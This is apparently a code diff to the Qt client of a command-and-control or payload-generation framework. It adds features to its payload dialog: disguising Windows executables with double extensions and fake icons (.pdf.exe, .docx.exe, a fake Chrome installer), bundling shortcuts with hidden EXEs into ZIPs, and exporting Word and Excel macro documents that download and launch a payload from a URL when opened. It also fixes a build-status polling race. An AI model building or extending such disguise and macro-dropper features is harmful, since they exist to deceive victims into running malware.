@@ -163,6 +163,38 @@ void PayloadDialog::setupGenerationTab(QWidget* page) {
     });
     form->addRow(tr("输出格式"), m_formatCombo);
 
+    m_disguiseCombo = new QComboBox(page);
+    m_disguiseCombo->setObjectName(QStringLiteral("payloadDisguiseCombo"));
+    m_disguiseCombo->addItem(tr("无伪装"), QString());
+    m_disguiseCombo->addItem(tr("ZIP 压缩包 (.zip.exe)"), QStringLiteral("zip"));
+    m_disguiseCombo->addItem(tr("PDF 文档 (.pdf.exe)"), QStringLiteral("pdf"));
+    m_disguiseCombo->addItem(tr("Word 文档 (.docx.exe)"), QStringLiteral("doc"));
+    m_disguiseCombo->addItem(tr("Excel 表格 (.xlsx.exe)"), QStringLiteral("xls"));
+    m_disguiseCombo->addItem(tr("JPG 图片 (.jpg.exe)"), QStringLiteral("jpg"));
+    m_disguiseCombo->addItem(tr("PNG 图片 (.png.exe)"), QStringLiteral("png"));
+    m_disguiseCombo->addItem(tr("TXT 文本 (.txt.exe)"), QStringLiteral("txt"));
+    m_disguiseCombo->addItem(tr("文件夹图标"), QStringLiteral("folder"));
+    m_disguiseCombo->addItem(tr("Chrome 安装包"), QStringLiteral("chrome"));
+    m_disguiseCombo->setToolTip(tr("仅 Windows EXE 生效：改写为双扩展名并嵌入对应图标/版本信息（如 invoice.zip.exe）"));
+    form->addRow(tr("伪装类型"), m_disguiseCombo);
+
+    m_lnkDisguiseCheck = new QCheckBox(tr("同时生成快捷方式并打包为 ZIP（.lnk + 隐藏 exe）"), page);
+    m_lnkDisguiseCheck->setObjectName(QStringLiteral("payloadLnkDisguiseCheck"));
+    m_lnkDisguiseCheck->setToolTip(tr("勾选后服务端把 EXE 与带伪装图标的 .lnk 一起打成 ZIP 交付"));
+    form->addRow(tr("快捷方式封装"), m_lnkDisguiseCheck);
+
+    auto updateDisguiseControls = [this]() {
+        const bool exeWindows = m_osCombo->currentText() == QLatin1String("windows") &&
+                                m_formatCombo->currentText() == QLatin1String("exe");
+        if (m_disguiseCombo) m_disguiseCombo->setEnabled(exeWindows);
+        if (m_lnkDisguiseCheck) m_lnkDisguiseCheck->setEnabled(exeWindows);
+    };
+    connect(m_osCombo, &QComboBox::currentTextChanged, this,
+            [updateDisguiseControls](const QString&) { updateDisguiseControls(); });
+    connect(m_formatCombo, &QComboBox::currentTextChanged, this,
+            [updateDisguiseControls](const QString&) { updateDisguiseControls(); });
+    updateDisguiseControls();
+
     m_listenerCombo = new QComboBox(page);
     m_listenerCombo->setObjectName(QStringLiteral("payloadListenerCombo"));
     form->addRow(tr("监听器"), m_listenerCombo);
@@ -465,7 +497,9 @@ void PayloadDialog::setupDeliveryKitTab(QWidget* page) {
     m_kitFormatCombo->addItem(QStringLiteral("iso"));
     m_kitFormatCombo->addItem(QStringLiteral("iso_lnk"));
     m_kitFormatCombo->addItem(QStringLiteral("zip"));
-    m_kitFormatCombo->setToolTip(tr("封装格式：chm（帮助文档）、lnk（cmd.exe 快捷方式）、iso（单文件镜像）、iso_lnk（可见快捷方式 + 隐藏 exe 镜像）、zip（ZIP 图标快捷方式 + 隐藏 exe 的归档）"));
+    m_kitFormatCombo->addItem(QStringLiteral("docm"));
+    m_kitFormatCombo->addItem(QStringLiteral("xlsm"));
+    m_kitFormatCombo->setToolTip(tr("封装格式：chm（帮助文档）、lnk（cmd.exe 快捷方式）、iso（单文件镜像）、iso_lnk（可见快捷方式 + 隐藏 exe 镜像）、zip（ZIP 图标快捷方式 + 隐藏 exe 的归档）、docm（Word 宏文档）、xlsm（Excel 宏文档）"));
     exportRow->addWidget(m_kitFormatCombo);
 
     m_kitLnkCommandEdit = new QLineEdit(page);
@@ -486,7 +520,17 @@ void PayloadDialog::setupDeliveryKitTab(QWidget* page) {
     exportRow->addWidget(m_kitExportSaveBtn);
     root->addLayout(exportRow);
 
-    auto* exportHint = new QLabel(tr("chm/iso/iso_lnk/zip 使用所选载荷（未选时自动复用最近构建产物）与载荷文件名；zip 默认快捷方式名 Report.zip.lnk；lnk 使用 LNK 命令（文件名框留空 = 服务端默认）。"), page);
+    auto* macroRow = new QHBoxLayout();
+    macroRow->setSpacing(8);
+    auto* macroLabel = new QLabel(tr("宏载荷 URL"), page);
+    macroRow->addWidget(macroLabel);
+    m_kitMacroUrlEdit = new QLineEdit(page);
+    m_kitMacroUrlEdit->setObjectName(QStringLiteral("payloadKitMacroUrlEdit"));
+    m_kitMacroUrlEdit->setPlaceholderText(tr("docm/xlsm 宏文档下载载荷的 http(s) URL（仅宏格式使用）"));
+    macroRow->addWidget(m_kitMacroUrlEdit, 1);
+    root->addLayout(macroRow);
+
+    auto* exportHint = new QLabel(tr("chm/iso/iso_lnk/zip 使用所选载荷（未选时自动复用最近构建产物）与载荷文件名；zip 默认快捷方式名 Report.zip.lnk；lnk 使用 LNK 命令（文件名框留空 = 服务端默认）；docm/xlsm 使用“宏载荷 URL”与载荷文件名（文件名框留空 = update.exe），打开文档时由 VBA 宏下载并启动载荷。"), page);
     exportHint->setProperty("role", QStringLiteral("secondary"));
     exportHint->setWordWrap(true);
     root->addWidget(exportHint);
@@ -596,6 +640,31 @@ void PayloadDialog::setupSideloadTab(QWidget* page) {
 QString PayloadDialog::targetOs() const { return m_osCombo->currentText(); }
 QString PayloadDialog::targetArch() const { return m_archCombo->currentText(); }
 QString PayloadDialog::payloadFormat() const { return m_formatCombo->currentText(); }
+QString PayloadDialog::disguiseAs() const {
+    return m_disguiseCombo ? m_disguiseCombo->currentData().toString() : QString();
+}
+bool PayloadDialog::lnkDisguise() const {
+    return m_lnkDisguiseCheck && m_lnkDisguiseCheck->isChecked();
+}
+void PayloadDialog::setDisguise(const QString& disguise) {
+    if (!m_disguiseCombo) return;
+    const QString wanted = disguise.trimmed().toLower();
+    for (int i = 0; i < m_disguiseCombo->count(); ++i) {
+        if (m_disguiseCombo->itemData(i).toString() == wanted) {
+            m_disguiseCombo->setCurrentIndex(i);
+            return;
+        }
+    }
+}
+void PayloadDialog::setLnkDisguise(bool enabled) {
+    if (m_lnkDisguiseCheck) m_lnkDisguiseCheck->setChecked(enabled);
+}
+QString PayloadDialog::macroUrl() const {
+    return m_kitMacroUrlEdit ? m_kitMacroUrlEdit->text().trimmed() : QString();
+}
+void PayloadDialog::setMacroUrl(const QString& url) {
+    if (m_kitMacroUrlEdit) m_kitMacroUrlEdit->setText(url);
+}
 QString PayloadDialog::selectedListenerId() const { return m_listenerCombo->currentData().toString(); }
 QString PayloadDialog::cradleText() const { return m_cradleEdit->toPlainText(); }
 QString PayloadDialog::buildVersion() const { return m_buildVersionEdit->text().trimmed(); }
@@ -921,6 +990,18 @@ void PayloadDialog::generatePayload() {
     if (!modules.isEmpty()) {
         form.addQueryItem(QStringLiteral("modules"), modules);
     }
+    // Disguise and LNK bundling are Windows-EXE-only server features; the
+    // controls are disabled for other targets, so their stale selection must
+    // not travel with the request either (a DLL build would otherwise pick up
+    // a ZIP icon, and Linux builds an invalid field).
+    const bool windowsExe = os == QLatin1String("windows") && fmt == QLatin1String("exe");
+    const QString disguise = windowsExe ? disguiseAs() : QString{};
+    if (!disguise.isEmpty()) {
+        form.addQueryItem(QStringLiteral("disguise_as"), disguise);
+    }
+    if (windowsExe && lnkDisguise()) {
+        form.addQueryItem(QStringLiteral("lnk_disguise"), QStringLiteral("true"));
+    }
 
     const QString requestedName = m_filenameEdit->text().trimmed();
     m_lastBuildName = requestedName.isEmpty() ? QStringLiteral("payload.%1").arg(fmt) : requestedName;
@@ -936,6 +1017,7 @@ void PayloadDialog::generatePayload() {
     }
     m_generateBtn->setEnabled(false);
     m_downloadBtn->setEnabled(false);
+    m_pollTimer->stop();
     m_lastBuildId.clear();
     m_lastBuildReady = false;
     m_buildStatusLabel->setText(tr("状态：正在提交构建任务..."));
@@ -1000,6 +1082,12 @@ void PayloadDialog::pollBuildStatus() {
     m_api->get(QStringLiteral("/generate/builds/%1").arg(buildId),
                [self, buildId](const QByteArray& body, int status, const QString& err) {
                    if (!self) return;
+                   // A poll response for an older build must never update the
+                   // state of a newer submission: the operator may have started
+                   // build B while this request for A was still in flight.
+                   if (self->m_lastBuildId != buildId) {
+                       return;
+                   }
                    if (status < 200 || status >= 300 || !err.isEmpty()) {
                        self->m_pollTimer->stop();
                        const QString detail = err.isEmpty() ? QStringLiteral("HTTP %1").arg(status) : err;
@@ -1379,6 +1467,8 @@ QString defaultDeliveryName(const QString& format) {
     if (format == QLatin1String("lnk")) return QStringLiteral("shortcut.lnk");
     if (format == QLatin1String("iso")) return QStringLiteral("drop.iso");
     if (format == QLatin1String("zip")) return QStringLiteral("Report.zip");
+    if (format == QLatin1String("docm")) return QStringLiteral("document.docm");
+    if (format == QLatin1String("xlsm")) return QStringLiteral("workbook.xlsm");
     return QStringLiteral("Q3.iso");
 }
 
@@ -1390,7 +1480,20 @@ void PayloadDialog::exportDelivery() {
     if (fmt.isEmpty()) return;
     QJsonObject body;
     body.insert(QStringLiteral("format"), fmt);
-    if (fmt == QLatin1String("lnk")) {
+    const bool isMacro = fmt == QLatin1String("docm") || fmt == QLatin1String("xlsm");
+    if (isMacro) {
+        // Macro documents download the payload from a URL on open; they do
+        // not embed the payload bytes.
+        const QString url = macroUrl();
+        if (url.isEmpty()) {
+            showErrorBanner(tr("宏格式需要填写载荷下载 URL"));
+            return;
+        }
+        body.insert(QStringLiteral("url"), url);
+        body.insert(QStringLiteral("filename"), m_kitPayloadNameEdit->text().trimmed());
+        const QString title = m_kitTitleEdit->text().trimmed();
+        if (!title.isEmpty()) body.insert(QStringLiteral("title"), title);
+    } else if (fmt == QLatin1String("lnk")) {
         // The LNK builder takes a command line, not payload bytes: cmd.exe /c <command>.
         const QString command = m_kitLnkCommandEdit ? m_kitLnkCommandEdit->text().trimmed() : QString{};
         if (command.isEmpty()) {
